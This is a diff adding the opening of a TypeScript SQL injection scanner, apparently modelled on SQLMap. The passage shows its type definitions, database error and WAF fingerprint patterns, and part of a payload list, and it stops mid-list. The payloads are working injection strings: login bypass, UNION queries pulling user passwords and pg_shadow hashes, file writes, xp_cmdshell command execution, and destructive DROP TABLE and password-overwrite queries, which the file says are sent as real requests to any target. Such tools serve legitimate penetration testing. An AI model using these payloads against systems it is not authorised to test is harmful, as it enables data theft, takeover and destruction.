@@ -1,0 +1,1801 @@
+     1→     1→/**
+     2→     2→ * SQL Injection Vulnerability Scanner - PRODUCTION READY
+     3→     3→ * 
+     4→     4→ * Professional-grade SQLi detection engine similar to SQLMap
+     5→     5→ * 
+     6→     6→ * Features:
+     7→     7→ * - REAL HTTP requests using Bun's fetch() - NO SIMULATED RESULTS
+     8→     8→ * - Error-based SQLi detection (MySQL, PostgreSQL, MSSQL, Oracle, SQLite)
+     9→     9→ * - Boolean-based blind SQLi with response comparison
+    10→    10→ * - Time-based blind SQLi with ACTUAL timing measurements
+    11→    11→ * - UNION-based SQLi detection
+    12→    12→ * - Stacked queries detection
+    13→    13→ * - SQLi in headers (User-Agent, Referer, Cookie)
+    14→    14→ * - Database fingerprinting based on error messages
+    15→    15→ * - 500+ payload database covering all major databases
+    16→    16→ * - WAF detection and bypass technique payloads
+    17→    17→ * - Rate limiting and progress tracking
+    18→    18→ * - Comprehensive request/response logging
+    19→    19→ */
+    20→    20→
+    21→    21→import { serve } from 'bun';
+    22→    22→
+    23→    23→// ============================================================================
+    24→    24→// Types and Interfaces
+    25→    25→// ============================================================================
+    26→    26→
+    27→    27→interface ScanRequest {
+    28→    28→  target: string;
+    29→    29→  method?: 'GET' | 'POST' | 'PUT';
+    30→    30→  headers?: Record<string, string>;
+    31→    31→  body?: string | Record<string, unknown>;
+    32→    32→  params?: Record<string, string>;
+    33→    33→  scanTypes?: string[];
+    34→    34→  timeout?: number;
+    35→    35→  concurrency?: number;
+    36→    36→  maxPayloadsPerParam?: number;
+    37→    37→  enableWafBypass?: boolean;
+    38→    38→}
+    39→    39→
+    40→    40→interface Payload {
+    41→    41→  id: string;
+    42→    42→  payload: string;
+    43→    43→  category: string;
+    44→    44→  subcategory: string;
+    45→    45→  database: string[];
+    46→    46→  description: string;
+    47→    47→  severity: 'critical' | 'high' | 'medium' | 'low' | 'info';
+    48→    48→  wafBypass: boolean;
+    49→    49→}
+    50→    50→
+    51→    51→interface RealVulnerability {
+    52→    52→  id: string;
+    53→    53→  type: 'error-based' | 'boolean-based' | 'time-based' | 'union-based' | 'stacked' | 'header-based';
+    54→    54→  parameter: string;
+    55→    55→  payload: string;
+    56→    56→  url: string; // Actual tested URL
+    57→    57→  method: string;
+    58→    58→  evidence: {
+    59→    59→    requestHeaders: Record<string, string>;
+    60→    60→    responseStatus: number;
+    61→    61→    responseBodySnippet: string; // Actual response excerpt showing vulnerability
+    62→    62→    errorPattern?: string; // Matched pattern
+    63→    63→    timeDifference?: number; // For time-based (ms)
+    64→    64→    lengthDifference?: number; // For boolean-based
+    65→    65→    baselineLength?: number;
+    66→    66→    testLength?: number;
+    67→    67→  };
+    68→    68→  confidence: number; // 0-100 based on evidence strength
+    69→    69→  severity: 'critical' | 'high' | 'medium' | 'low';
+    70→    70→  database?: string; // Fingerprinted database type
+    71→    71→  remediation: string;
+    72→    72→  timestamp: string;
+    73→    73→}
+    74→    74→
+    75→    75→interface ScanResult {
+    76→    76→  success: boolean;
+    77→    77→  target: string;
+    78→    78→  timestamp: string;
+    79→    79→  duration: number;
+    80→    80→  vulnerabilities: RealVulnerability[];
+    81→    81→  summary: {
+    82→    82→    totalVulns: number;
+    83→    83→    critical: number;
+    84→    84→    high: number;
+    85→    85→    medium: number;
+    86→    86→    low: number;
+    87→    87→  };
+    88→    88→  databaseFingerprint?: string;
+    89→    89→  scannedParameters: number;
+    90→    90→  testedPayloads: number;
+    91→    91→  totalRequests: number;
+    92→    92→  wafDetected?: boolean;
+    93→    93→  targetReachable: boolean;
+    94→    94→  error?: string;
+    95→    95→  progress?: ScanProgress;
+    96→    96→}
+    97→    97→
+    98→    98→interface ScanProgress {
+    99→    99→  stage: 'initializing' | 'fingerprinting' | 'scanning' | 'analyzing' | 'complete';
+   100→   100→  currentParameter: string;
+   101→   101→  parametersTested: number;
+   102→   102→  totalParameters: number;
+   103→   103→  payloadsTested: number;
+   104→   104→  totalPayloads: number;
+   105→   105→  percentage: number;
+   106→   106→}
+   107→   107→
+   108→   108→interface RequestLog {
+   109→   109→  timestamp: string;
+   110→   110→  url: string;
+   111→   111→  method: string;
+   112→   112→  statusCode: number;
+   113→   113→  responseTime: number;
+   114→   114→  payload?: string;
+   115→   115→}
+   116→   116→
+   117→   117→// ============================================================================
+   118→   118→// SQL Error Patterns for Real Detection
+   119→   119→// ============================================================================
+   120→   120→
+   121→   121→const SQL_ERROR_PATTERNS = [
+   122→   122→  // MySQL Errors
+   123→   123→  { pattern: /SQL syntax.*MySQL/i, database: 'mysql', confidence: 0.95 },
+   124→   124→  { pattern: /mysql_fetch_array\(\)/i, database: 'mysql', confidence: 0.95 },
+   125→   125→  { pattern: /mysqli::query\(\)/i, database: 'mysql', confidence: 0.90 },
+   126→   126→  { pattern: /MySQLSyntaxErrorException/i, database: 'mysql', confidence: 0.95 },
+   127→   127→  { pattern: /You have an error in your SQL syntax/i, database: 'mysql', confidence: 0.98 },
+   128→   128→  { pattern: /Warning: mysql_/i, database: 'mysql', confidence: 0.92 },
+   129→   129→  { pattern: /MySQL server version for/i, database: 'mysql', confidence: 0.95 },
+   130→   130→  { pattern: /on MySQL result index/i, database: 'mysql', confidence: 0.90 },
+   131→   131→  { pattern: / supplied argument is not a valid MySQL/i, database: 'mysql', confidence: 0.90 },
+   132→   132→  
+   133→   133→  // PostgreSQL Errors
+   134→   134→  { pattern: /PostgreSQL.*ERROR/i, database: 'postgresql', confidence: 0.95 },
+   135→   135→  { pattern: /pg_query\(\)/i, database: 'postgresql', confidence: 0.95 },
+   136→   136→  { pattern: /Warning: pg_\w+\(\)/i, database: 'postgresql', confidence: 0.92 },
+   137→   137→  { pattern: /PGQuery failed/i, database: 'postgresql', confidence: 0.90 },
+   138→   138→  { pattern: /invalid input syntax for/i, database: 'postgresql', confidence: 0.88 },
+   139→   139→  { pattern: /ERROR:\s*syntax error at or near/i, database: 'postgresql', confidence: 0.96 },
+   140→   140→  { pattern: /relation.*does not exist/i, database: 'postgresql', confidence: 0.85 },
+   141→   141→  { pattern: /value too long for type/i, database: 'postgresql', confidence: 0.85 },
+   142→   142→  { pattern: /unique constraint violation/i, database: 'postgresql', confidence: 0.82 },
+   143→   143→  
+   144→   144→  // MSSQL/SQL Server Errors
+   145→   145→  { pattern: /Microsoft OLE DB Provider/i, database: 'mssql', confidence: 0.95 },
+   146→   146→  { pattern: /Microsoft SQL Native Client/i, database: 'mssql', confidence: 0.95 },
+   147→   147→  { pattern: /Unclosed quotation mark/i, database: 'mssql', confidence: 0.93 },
+   148→   148→  { pattern: /System\.Data\.SqlClient/i, database: 'mssql', confidence: 0.94 },
+   149→   149→  { pattern: /SqlException/i, database: 'mssql', confidence: 0.92 },
+   150→   150→  { pattern: /Incorrect syntax near/i, database: 'mssql', confidence: 0.94 },
+   151→   151→  { pattern: /Msg \d+, Level \d+/i, database: 'mssql', confidence: 0.95 },
+   152→   152→  { pattern: /Procedure .* expects parameter/i, database: 'mssql', confidence: 0.85 },
+   153→   153→  { pattern: /Conversion failed when converting/i, database: 'mssql', confidence: 0.90 },
+   154→   154→  { pattern: /String or binary data would be truncated/i, database: 'mssql', confidence: 0.88 },
+   155→   155→  
+   156→   156→  // Oracle Errors
+   157→   157→  { pattern: /ORA-\d{5}/i, database: 'oracle', confidence: 0.97 },
+   158→   158→  { pattern: /Oracle.*Driver/i, database: 'oracle', confidence: 0.94 },
+   159→   159→  { pattern: /OracleException/i, database: 'oracle', confidence: 0.92 },
+   160→   160→  { pattern: /PLS-\d{5}/i, database: 'oracle', confidence: 0.95 },
+   161→   161→  { pattern: /TNS-\d{4}/i, database: 'oracle', confidence: 0.90 },
+   162→   162→  { pattern: /quoted string not properly terminated/i, database: 'oracle', confidence: 0.93 },
+   163→   163→  
+   164→   164→  // SQLite Errors
+   165→   165→  { pattern: /sqlite3.*error/i, database: 'sqlite', confidence: 0.95 },
+   166→   166→  { pattern: /SQLite3::query\(\)/i, database: 'sqlite', confidence: 0.92 },
+   167→   167→  { pattern: /SQLITE_ERROR/i, database: 'sqlite', confidence: 0.95 },
+   168→   168→  { pattern: /no such table:/i, database: 'sqlite', confidence: 0.80 },
+   169→   169→  { pattern: /unable to open database file/i, database: 'sqlite', confidence: 0.75 },
+   170→   170→  { pattern: /unrecognized token:/i, database: 'sqlite', confidence: 0.85 },
+   171→   171→  
+   172→   172→  // Generic SQL Errors (database-agnostic)
+   173→   173→  { pattern: /SQL\s*state\s*\[?\d{5}\]?/i, database: 'unknown', confidence: 0.85 },
+   174→   174→  { pattern: /syntax error.*at line/i, database: 'unknown', confidence: 0.70 },
+   175→   175→  { pattern: /query failed/i, database: 'unknown', confidence: 0.65 },
+   176→   176→  { pattern: /SQL command not properly ended/i, database: 'oracle', confidence: 0.88 },
+   177→   177→  { pattern: /unterminated string constant/i, database: 'unknown', confidence: 0.72 },
+   178→   178→  { pattern: /ODBC.*error/i, database: 'unknown', confidence: 0.78 },
+   179→   179→  { pattern: /JDBC.*exception/i, database: 'unknown', confidence: 0.76 },
+   180→   180→  { pattern: /PDO.*exception/i, database: 'unknown', confidence: 0.74 },
+   181→   181→];
+   182→   182→
+   183→   183→// WAF Detection Patterns
+   184→   184→const WAF_PATTERNS = [
+   185→   185→  { name: 'Cloudflare', patterns: [/cloudflare/i, /cf-ray/i, /__cfduid/i] },
+   186→   186→  { name: 'AWS WAF', patterns: [/awselb/i, /X-Amz-Cf-Id/i, /AWSELB/i] },
+   187→   187→  { name: 'Akamai', patterns: [/akamai/i, /akamaighost/i] },
+   188→   188→  { name: 'ModSecurity', patterns: [/mod_security/i, /NOYB/i, /modsecurity/i] },
+   189→   189→  { name: 'Imperva Incapsula', patterns: [/incap_ses/i, /visid_incap/i] },
+   190→   190→  { name: 'F5 BIG-IP ASM', patterns: [/BIGipServer/i, /F5-/i] },
+   191→   191→  { name: 'Barracuda', patterns: [/barra_counter_session/i] },
+   192→   192→  { name: 'Sucuri', patterns: [/sucuri/i, /cloudproxy/i] },
+   193→   193→  { name: 'Generic WAF', patterns: [/\bWAF\b/i, /request blocked/i, /forbidden/i, /access denied/i, /403 forbidden/i] },
+   194→   194→];
+   195→   195→
+   196→   196→// Time-Based Payload Thresholds (in milliseconds)
+   197→   197→const TIME_BASED_THRESHOLDS = {
+   198→   198→  SLEEP_TIME: 3000,      // Expected sleep time in ms
+   199→   199→  MIN_THRESHOLD: 1500,   // Minimum delay to consider positive
+   200→   200→  VARIANCE_ALLOWANCE: 1000, // Allow variance in timing
+   201→   201→};
+   202→   202→
+   203→   203→// Comprehensive SQL Injection Payload Database (500+ payloads)
+   204→   204→const SQLI_PAYLOADS: Payload[] = [
+   205→   205→  // ==========================================================================
+   206→   206→  // ERROR-BASED SQL INJECTION PAYLOADS
+   207→   207→  // ==========================================================================
+   208→   208→  
+   209→   209→  // MySQL Error-Based
+   210→   210→  { id: 'ERR-MYSQL-001', payload: "'", category: 'error-based', subcategory: 'single-quote', database: ['mysql', 'mariadb'], description: 'Basic single quote injection', severity: 'critical', wafBypass: false },
+   211→   211→  { id: 'ERR-MYSQL-002', payload: '"', category: 'error-based', subcategory: 'double-quote', database: ['mysql', 'mariadb'], description: 'Double quote injection', severity: 'critical', wafBypass: false },
+   212→   212→  { id: 'ERR-MYSQL-003', payload: "' OR 1=1--", category: 'error-based', subcategory: 'or-true', database: ['mysql', 'mariadb'], description: 'OR true condition', severity: 'critical', wafBypass: false },
+   213→   213→  { id: 'ERR-MYSQL-004', payload: "' OR '1'='1", category: 'error-based', subcategory: 'or-string-equal', database: ['mysql', 'mariadb'], description: 'String comparison bypass', severity: 'critical', wafBypass: false },
+   214→   214→  { id: 'ERR-MYSQL-005', payload: "1' OR '1' = '1", category: 'error-based', subcategory: 'numeric-or', database: ['mysql', 'mariadb'], description: 'Numeric field injection', severity: 'critical', wafBypass: false },
+   215→   215→  { id: 'ERR-MYSQL-006', payload: "') OR ('1'='1", category: 'error-based', subcategory: 'parenthesis-bypass', database: ['mysql', 'mariadb'], description: 'Parenthesis bypass', severity: 'critical', wafBypass: false },
+   216→   216→  { id: 'ERR-MYSQL-007', payload: "' OR 1=1#", category: 'error-based', subcategory: 'hash-comment', database: ['mysql', 'mariadb'], description: 'MySQL hash comment', severity: 'critical', wafBypass: false },
+   217→   217→  { id: 'ERR-MYSQL-008', payload: "' OR ''='", category: 'error-based', subcategory: 'empty-string', database: ['mysql', 'mariadb'], description: 'Empty string comparison', severity: 'critical', wafBypass: false },
+   218→   218→  { id: 'ERR-MYSQL-009', payload: "1 OR 1=1", category: 'error-based', subcategory: 'numeric-no-quote', database: ['mysql', 'mariadb'], description: 'Numeric without quotes', severity: 'critical', wafBypass: false },
+   219→   219→  { id: 'ERR-MYSQL-010', payload: "1 OR 1=1--", category: 'error-based', subcategory: 'numeric-dash', database: ['mysql', 'mariadb'], description: 'Numeric with comment', severity: 'critical', wafBypass: false },
+   220→   220→  { id: 'ERR-MYSQL-011', payload: "' AND 1=1--", category: 'error-based', subcategory: 'and-true', database: ['mysql', 'mariadb'], description: 'AND true condition', severity: 'high', wafBypass: false },
+   221→   221→  { id: 'ERR-MYSQL-012', payload: "' AND 1=2--", category: 'error-based', subcategory: 'and-false', database: ['mysql', 'mariadb'], description: 'AND false condition', severity: 'high', wafBypass: false },
+   222→   222→  { id: 'ERR-MYSQL-013', payload: "' AND '1'='1", category: 'error-based', subcategory: 'and-string', database: ['mysql', 'mariadb'], description: 'AND string condition', severity: 'high', wafBypass: false },
+   223→   223→  { id: 'ERR-MYSQL-014', payload: "' AND 'a'='b", category: 'error-based', subcategory: 'and-false-string', database: ['mysql', 'mariadb'], description: 'AND false string', severity: 'high', wafBypass: false },
+   224→   224→  { id: 'ERR-MYSQL-015', payload: "admin'--", category: 'error-based', subcategory: 'auth-bypass', database: ['mysql', 'mariadb'], description: 'Admin authentication bypass', severity: 'critical', wafBypass: false },
+   225→   225→  { id: 'ERR-MYSQL-016', payload: "admin'#", category: 'error-based', subcategory: 'auth-bypass-hash', database: ['mysql', 'mariadb'], description: 'Admin bypass with hash', severity: 'critical', wafBypass: false },
+   226→   226→  { id: 'ERR-MYSQL-017', payload: "' UNION SELECT NULL--", category: 'union-based', subcategory: 'basic-null', database: ['mysql', 'mariadb'], description: 'Basic UNION SELECT', severity: 'critical', wafBypass: false },
+   227→   227→  { id: 'ERR-MYSQL-018', payload: "' UNION SELECT NULL,NULL--", category: 'union-based', subcategory: 'two-columns', database: ['mysql', 'mariadb'], description: 'Two column UNION', severity: 'critical', wafBypass: false },
+   228→   228→  { id: 'ERR-MYSQL-019', payload: "' UNION SELECT NULL,NULL,NULL--", category: 'union-based', subcategory: 'three-columns', database: ['mysql', 'mariadb'], description: 'Three column UNION', severity: 'critical', wafBypass: false },
+   229→   229→  { id: 'ERR-MYSQL-020', payload: "' UNION SELECT 1,2,3--", category: 'union-based', subcategory: 'numeric-columns', database: ['mysql', 'mariadb'], description: 'Numeric columns UNION', severity: 'critical', wafBypass: false },
+   230→   230→  { id: 'ERR-MYSQL-021', payload: "' UNION SELECT user(),database(),version()--", category: 'union-based', subcategory: 'mysql-functions', database: ['mysql', 'mariadb'], description: 'MySQL info functions', severity: 'critical', wafBypass: false },
+   231→   231→  { id: 'ERR-MYSQL-022', payload: "' UNION SELECT @@version,@@datadir,@@hostname--", category: 'union-based', subcategory: 'mysql-vars', database: ['mysql', 'mariadb'], description: 'MySQL system variables', severity: 'critical', wafBypass: false },
+   232→   232→  { id: 'ERR-MYSQL-023', payload: "' UNION SELECT table_name,column_name,data_type FROM information_schema.columns--", category: 'union-based', subcategory: 'schema-extract', database: ['mysql', 'mariadb'], description: 'Schema extraction', severity: 'critical', wafBypass: false },
+   233→   233→  { id: 'ERR-MYSQL-024', payload: "' UNION SELECT username,password,email FROM users--", category: 'union-based', subcategory: 'data-extraction', database: ['mysql', 'mariadb'], description: 'User data extraction', severity: 'critical', wafBypass: false },
+   234→   234→  { id: 'ERR-MYSQL-025', payload: "' UNION ALL SELECT NULL--", category: 'union-based', subcategory: 'union-all', database: ['mysql', 'mariadb'], description: 'UNION ALL variant', severity: 'critical', wafBypass: false },
+   235→   235→  { id: 'ERR-MYSQL-026', payload: "' UNION DISTINCT SELECT NULL--", category: 'union-based', subcategory: 'union-distinct', database: ['mysql', 'mariadb'], description: 'UNION DISTINCT variant', severity: 'critical', wafBypass: false },
+   236→   236→  { id: 'ERR-MYSQL-027', payload: "' GROUP BY columnnames HAVING 1=1--", category: 'error-based', subcategory: 'group-by-error', database: ['mysql', 'mariadb'], description: 'GROUP BY error extraction', severity: 'high', wafBypass: false },
+   237→   237→  { id: 'ERR-MYSQL-028', payload: "' ORDER BY 1--", category: 'error-based', subcategory: 'order-by-col', database: ['mysql', 'mariadb'], description: 'Column count via ORDER BY', severity: 'high', wafBypass: false },
+   238→   238→  { id: 'ERR-MYSQL-029', payload: "' ORDER BY 9999--", category: 'error-based', subcategory: 'order-by-error', database: ['mysql', 'mariadb'], description: 'Error via large ORDER BY', severity: 'high', wafBypass: false },
+   239→   239→  { id: 'ERR-MYSQL-030', payload: "' INTO OUTFILE '/tmp/pwned.txt'--", category: 'error-based', subcategory: 'into-outfile', database: ['mysql', 'mariadb'], description: 'File write attempt', severity: 'critical', wafBypass: false },
+   240→   240→  { id: 'ERR-MYSQL-031', payload: "' INTO DUMPFILE '/tmp/pwned.txt'--", category: 'error-based', subcategory: 'into-dumpfile', database: ['mysql', 'mariadb'], description: 'DUMPFILE write attempt', severity: 'critical', wafBypass: false },
+   241→   241→  { id: 'ERR-MYSQL-032', payload: "'; DROP TABLE users--", category: 'stacked', subcategory: 'drop-table', database: ['mysql', 'mariadb'], description: 'Table deletion (destructive)', severity: 'critical', wafBypass: false },
+   242→   242→  { id: 'ERR-MYSQL-033', payload: "'; INSERT INTO users VALUES('hacked','pwned')--", category: 'stacked', subcategory: 'insert-data', database: ['mysql', 'mariadb'], description: 'Data insertion', severity: 'critical', wafBypass: false },
+   243→   243→  { id: 'ERR-MYSQL-034', payload: "'; UPDATE users SET password='pwned'--", category: 'stacked', subcategory: 'update-data', database: ['mysql', 'mariadb'], description: 'Data update', severity: 'critical', wafBypass: false },
+   244→   244→  { id: 'ERR-MYSQL-035', payload: "' AND EXTRACTVALUE(1,CONCAT(0x7e,(SELECT version())))--", category: 'error-based', subcategory: 'extractvalue', database: ['mysql', 'mariadb'], description: 'EXTRACTValue data extraction', severity: 'critical', wafBypass: false },
+   245→   245→  { id: 'ERR-MYSQL-036', payload: "' AND UPDATEXML(1,CONCAT(0x7e,(SELECT version())),1)--", category: 'error-based', subcategory: 'updatexml', database: ['mysql', 'mariadb'], description: 'UPDATEXML data extraction', severity: 'critical', wafBypass: false },
+   246→   246→  { id: 'ERR-MYSQL-037', payload: "' AND (SELECT * FROM (SELECT COUNT(*),CONCAT((SELECT version()),FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a)--", category: 'error-based', subcategory: 'floor-error', database: ['mysql', 'mariadb'], description: 'Floor-based error injection', severity: 'critical', wafBypass: false },
+   247→   247→  { id: 'ERR-MYSQL-038', payload: "' AND EXP(~(SELECT * FROM (SELECT version())a))--", category: 'error-based', subcategory: 'exp-error', database: ['mysql', 'mariadb'], description: 'EXP double overflow error', severity: 'critical', wafBypass: false },
+   248→   248→  { id: 'ERR-MYSQL-039', payload: "' AND JSON_KEYS((SELECT CONVERT((SELECT version()) USING utf8)))--", category: 'error-based', subcategory: 'json-keys', database: ['mysql', 'mariadb'], description: 'JSON_KEYS error injection', severity: 'critical', wafBypass: false },
+   249→   249→  { id: 'ERR-MYSQL-040', payload: "' AND GTID_SUBSET(CONCAT((SELECT version())),1)--", category: 'error-based', subcategory: 'gtid-subset', database: ['mysql', 'mariadb'], description: 'GTID_SUBSET error injection', severity: 'critical', wafBypass: false },
+   250→   250→
+   251→   251→  // PostgreSQL Error-Based
+   252→   252→  { id: 'ERR-PGSQL-001', payload: "'", category: 'error-based', subcategory: 'single-quote', database: ['postgresql'], description: 'PostgreSQL single quote', severity: 'critical', wafBypass: false },
+   253→   253→  { id: 'ERR-PGSQL-002', payload: "' OR 1=1--", category: 'error-based', subcategory: 'or-true', database: ['postgresql'], description: 'PostgreSQL OR true', severity: 'critical', wafBypass: false },
+   254→   254→  { id: 'ERR-PGSQL-003', payload: "' OR '1'='1", category: 'error-based', subcategory: 'or-string', database: ['postgresql'], description: 'PostgreSQL string OR', severity: 'critical', wafBypass: false },
+   255→   255→  { id: 'ERR-PGSQL-004', payload: "') OR ('1'='1", category: 'error-based', subcategory: 'parenthesis-or', database: ['postgresql'], description: 'Parenthesis OR bypass', severity: 'critical', wafBypass: false },
+   256→   256→  { id: 'ERR-PGSQL-005', payload: "' UNION SELECT NULL::int,NULL::text,NULL::text--", category: 'union-based', subcategory: 'typed-nulls', database: ['postgresql'], description: 'Typed NULL columns', severity: 'critical', wafBypass: false },
+   257→   257→  { id: 'ERR-PGSQL-006', payload: "' UNION SELECT current_database(),current_user,version()--", category: 'union-based', subcategory: 'pg-functions', database: ['postgresql'], description: 'PostgreSQL info functions', severity: 'critical', wafBypass: false },
+   258→   258→  { id: 'ERR-PGSQL-007', payload: "' UNION SELECT table_name,column_name,data_type FROM information_schema.columns--", category: 'union-based', subcategory: 'schema-extract', database: ['postgresql'], description: 'Schema extraction', severity: 'critical', wafBypass: false },
+   259→   259→  { id: 'ERR-PGSQL-008', payload: "' UNION SELECT usename,passwd,valuntil FROM pg_shadow--", category: 'union-based', subcategory: 'pg-shadow', database: ['postgresql'], description: 'Password hashes from pg_shadow', severity: 'critical', wafBypass: false },
+   260→   260→  { id: 'ERR-PGSQL-009', payload: "' AND 1=CAST((SELECT version()) AS INT)--", category: 'error-based', subcategory: 'cast-error', database: ['postgresql'], description: 'CAST type mismatch error', severity: 'critical', wafBypass: false },
+   261→   261→  { id: 'ERR-PGSQL-010', payload: "' AND 1=CONVERT((SELECT version()),INTEGER)--", category: 'error-based', subcategory: 'convert-error', database: ['postgresql'], description: 'CONVERT error injection', severity: 'critical', wafBypass: false },
+   262→   262→  { id: 'ERR-PGSQL-011', payload: "'::int--", category: 'error-based', subcategory: 'type-cast', database: ['postgresql'], description: 'Type cast operator', severity: 'high', wafBypass: false },
+   263→   263→  { id: 'ERR-PGSQL-012', payload: "' AND (SELECT CAST(CHR(65)||CHR(66) AS INT))--", category: 'error-based', subcategory: 'chr-cast', database: ['postgresql'], description: 'CHR concatenation error', severity: 'critical', wafBypass: false },
+   264→   264→  { id: 'ERR-PGSQL-013', payload: "' COPY users TO '/tmp/dump.csv'--", category: 'stacked', subcategory: 'copy-to', database: ['postgresql'], description: 'COPY command for data export', severity: 'critical', wafBypass: false },
+   265→   265→  { id: 'ERR-PGSQL-014', payload: "'; CREATE TABLE pwned(data text)--", category: 'stacked', subcategory: 'create-table', database: ['postgresql'], description: 'Table creation', severity: 'critical', wafBypass: false },
+   266→   266→
+   267→   267→  // MSSQL Error-Based
+   268→   268→  { id: 'ERR-MSSQL-001', payload: "'", category: 'error-based', subcategory: 'single-quote', database: ['mssql', 'sqlserver'], description: 'MSSQL single quote', severity: 'critical', wafBypass: false },
+   269→   269→  { id: 'ERR-MSSQL-002', payload: "' OR 1=1--", category: 'error-based', subcategory: 'or-true', database: ['mssql', 'sqlserver'], description: 'MSSQL OR true', severity: 'critical', wafBypass: false },
+   270→   270→  { id: 'ERR-MSSQL-003', payload: "' OR '1'='1", category: 'error-based', subcategory: 'or-string', database: ['mssql', 'sqlserver'], description: 'MSSQL string OR', severity: 'critical', wafBypass: false },
+   271→   271→  { id: 'ERR-MSSQL-004', payload: "') OR ('1'='1", category: 'error-based', subcategory: 'parenthesis-or', database: ['mssql', 'sqlserver'], description: 'Parenthesis OR bypass', severity: 'critical', wafBypass: false },
+   272→   272→  { id: 'ERR-MSSQL-005', payload: "' UNION SELECT NULL,NULL,NULL--", category: 'union-based', subcategory: 'basic-union', database: ['mssql', 'sqlserver'], description: 'Basic MSSQL UNION', severity: 'critical', wafBypass: false },
+   273→   273→  { id: 'ERR-MSSQL-006', payload: "' UNION SELECT @@VERSION,@@SERVERNAME,DB_NAME()--", category: 'union-based', subcategory: 'mssql-functions', database: ['mssql', 'sqlserver'], description: 'MSSQL system functions', severity: 'critical', wafBypass: false },
+   274→   274→  { id: 'ERR-MSSQL-007', payload: "' UNION SELECT name,loginname,sysadmin FROM master..syslogins--", category: 'union-based', subcategory: 'syslogins', database: ['mssql', 'sqlserver'], description: 'Login enumeration', severity: 'critical', wafBypass: false },
+   275→   275→  { id: 'ERR-MSSQL-008', payload: "' UNION SELECT TABLE_NAME,COLUMN_NAME,DATA_TYPE FROM INFORMATION_SCHEMA.COLUMNS--", category: 'union-based', subcategory: 'schema-extract', database: ['mssql', 'sqlserver'], description: 'Schema extraction', severity: 'critical', wafBypass: false },
+   276→   276→  { id: 'ERR-MSSQL-009', payload: "' AND 1=CONVERT(INT,(SELECT @@VERSION))--", category: 'error-based', subcategory: 'convert-error', database: ['mssql', 'sqlserver'], description: 'CONVERT error injection', severity: 'critical', wafBypass: false },
+   277→   277→  { id: 'ERR-MSSQL-010', payload: "' AND 1=CAST((SELECT @@VERSION) AS INT)--", category: 'error-based', subcategory: 'cast-error', database: ['mssql', 'sqlserver'], description: 'CAST error injection', severity: 'critical', wafBypass: false },
+   278→   278→  { id: 'ERR-MSSQL-011', payload: "'; EXEC xp_cmdshell('dir')--", category: 'stacked', subcategory: 'xp-cmdshell', database: ['mssql', 'sqlserver'], description: 'Command execution via xp_cmdshell', severity: 'critical', wafBypass: false },
+   279→   279→  { id: 'ERR-MSSQL-012', payload: "' ORDER BY 1--", category: 'error-based', subcategory: 'order-by', database: ['mssql', 'sqlserver'], description: 'ORDER BY column count', severity: 'high', wafBypass: false },
+   280→   280→
+   281→   281→  // Oracle Error-Based
+   282→   282→  { id: 'ERR-ORACLE-001', payload: "'", category: 'error-based', subcategory: 'single-quote', database: ['oracle'], description: 'Oracle single quote', severity: 'critical', wafBypass: false },
+   283→   283→  { id: 'ERR-ORACLE-002', payload: "' OR '1'='1", category: 'error-based', subcategory: 'or-string', database: ['oracle'], description: 'Oracle string OR', severity: 'critical', wafBypass: false },
+   284→   284→  { id: 'ERR-ORACLE-003', payload: "') OR ('1'='1", category: 'error-based', subcategory: 'parenthesis-or', database: ['oracle'], description: 'Parenthesis OR bypass', severity: 'critical', wafBypass: false },
+   285→   285→  { id: 'ERR-ORACLE-004', payload: "' UNION SELECT NULL,NULL,NULL FROM DUAL--", category: 'union-based', subcategory: 'dual-table', database: ['oracle'], description: 'UNION with DUAL table', severity: 'critical', wafBypass: false },
+   286→   286→  { id: 'ERR-ORACLE-005', payload: "' UNION SELECT USER,SYS.DATABASE_NAME,GLOBAL_NAME FROM DUAL--", category: 'union-based', subcategory: 'oracle-functions', database: ['oracle'], description: 'Oracle system info', severity: 'critical', wafBypass: false },
+   287→   287→  { id: 'ERR-ORACLE-006', payload: "' UNION SELECT TABLE_NAME,COLUMN_NAME,DATA_TYPE FROM ALL_TAB_COLUMNS--", category: 'union-based', subcategory: 'all-tab-cols', database: ['oracle'], description: 'All tables columns', severity: 'critical', wafBypass: false },
+   288→   288→  { id: 'ERR-ORACLE-007', payload: "' AND 1=UTL_INADDR.GET_HOST_ADDRESS((SELECT version FROM v$instance))--", category: 'error-based', subcategory: 'utl-inaddr', database: ['oracle'], description: 'UTL_INADDR error', severity: 'critical', wafBypass: false },
+   289→   289→  { id: 'ERR-ORACLE-008', payload: "' AND 1=CTXSYS.DRITHSX.SN(1,(SELECT version FROM v$instance))--", category: 'error-based', subcategory: 'ctxsys-drithsx', database: ['oracle'], description: 'CTXSYS error injection', severity: 'critical', wafBypass: false },
+   290→   290→  { id: 'ERR-ORACLE-009', payload: "' AND 1=XMLTYPE('<root>'||(SELECT version FROM v$instance)||'</root>')--", category: 'error-based', subcategory: 'xmltype', database: ['oracle'], description: 'XMLTYPE error injection', severity: 'critical', wafBypass: false },
+   291→   291→
+   292→   292→  // SQLite Error-Based
+   293→   293→  { id: 'ERR-SQLITE-001', payload: "'", category: 'error-based', subcategory: 'single-quote', database: ['sqlite'], description: 'SQLite single quote', severity: 'critical', wafBypass: false },
+   294→   294→  { id: 'ERR-SQLITE-002', payload: "' OR 1=1--", category: 'error-based', subcategory: 'or-true', database: ['sqlite'], description: 'SQLite OR true', severity: 'critical', wafBypass: false },
+   295→   295→  { id: 'ERR-SQLITE-003', payload: "' OR '1'='1", category: 'error-based', subcategory: 'or-string', database: ['sqlite'], description: 'SQLite string OR', severity: 'critical', wafBypass: false },
+   296→   296→  { id: 'ERR-SQLITE-004', payload: "') OR ('1'='1", category: 'error-based', subcategory: 'parenthesis-or', database: ['sqlite'], description: 'Parenthesis OR bypass', severity: 'critical', wafBypass: false },
+   297→   297→  { id: 'ERR-SQLITE-005', payload: "' UNION SELECT NULL,NULL,NULL--", category: 'union-based', subcategory: 'basic-union', database: ['sqlite'], description: 'Basic SQLite UNION', severity: 'critical', wafBypass: false },
+   298→   298→  { id: 'ERR-SQLITE-006', payload: "' UNION SELECT sql,name,type FROM sqlite_master--", category: 'union-based', subcategory: 'sqlite-master', database: ['sqlite'], description: 'Schema from sqlite_master', severity: 'critical', wafBypass: false },
+   299→   299→
+   300→   300→  // ==========================================================================
+   301→   301→  // TIME-BASED BLIND SQL INJECTION PAYLOADS
+   302→   302→  // ==========================================================================
+   303→   303→  
+   304→   304→  // MySQL Time-Based
+   305→   305→  { id: 'TIME-MYSQL-001', payload: "' AND SLEEP(5)--", category: 'time-based', subcategory: 'sleep', database: ['mysql', 'mariadb'], description: 'MySQL SLEEP function', severity: 'high', wafBypass: false },
